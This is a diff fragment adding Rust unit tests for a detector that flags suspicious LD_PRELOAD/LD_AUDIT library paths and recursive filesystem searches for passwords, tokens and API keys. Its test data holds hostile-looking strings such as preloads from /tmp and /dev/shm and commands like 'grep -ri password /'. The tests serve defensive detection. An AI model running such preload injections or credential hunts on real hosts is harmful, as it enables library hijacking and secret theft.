+            assert!(suspicious_preload(e), "{e}");
+        }
+        // bare names come from the system library paths; system libraries are root-owned; $LIB tokens
+        for e in ["", "libjemalloc.so.2", "libfakeroot-sysv.so", "/usr/$LIB/libgtk3-nocsd.so.0", "/does/not/exist/on/this/host.so", "/usr/bin/env", "/bin/sh"] {
+            assert!(!suspicious_preload(e), "{e}");
+        }
+        assert_eq!(preload_findings("sh -c LD_PRELOAD=/tmp/T1.so ls").map(|x| x.1), Some("/tmp/T1.so".into()));
+        assert_eq!(preload_findings("LD_AUDIT='/dev/shm/a.so'").map(|x| x.0), Some("LD_AUDIT".into()));
+        assert_eq!(preload_findings("LD_PRELOAD='libeatmydata.so /var/tmp/x.so'").map(|x| x.1), Some("/var/tmp/x.so".into()));
+        assert!(preload_findings("LD_PRELOAD=libjemalloc.so.2 ./server --port 80").is_none(), "only the value, not the program after it");
+        assert!(preload_findings("ls -la /tmp").is_none());
+    }
+
+    #[test]
+    fn recursive_secret_search() {
+        for c in ["grep -ri password /", "grep -R -i 'api_key' /etc", "egrep -rl passw|secret /home", "rg -i token ~", "grep --recursive -n secret /var/",
+            "find / -type f -exec grep -l password {} +"] {
+            assert!(secret_grep(c), "{c}");
+            assert_eq!(credential_hunt(c).map(|x| x.0), Some("medium"), "{c}");
+        }
+        // one application's folder, not recursive, or no secret word
+        for c in ["grep -r password /etc/nginx", "grep -ri password /var/www/shop", "grep password /etc/passwd", "grep -r TODO /", "rg -i error /var/log/nginx",
+            "grep -rn listen /etc/nginx/sites-enabled/", "find /var/www -name '*.php' -exec grep -l eval {} +"] {
+            assert!(!secret_grep(c), "{c}");
+        }
     }
 }
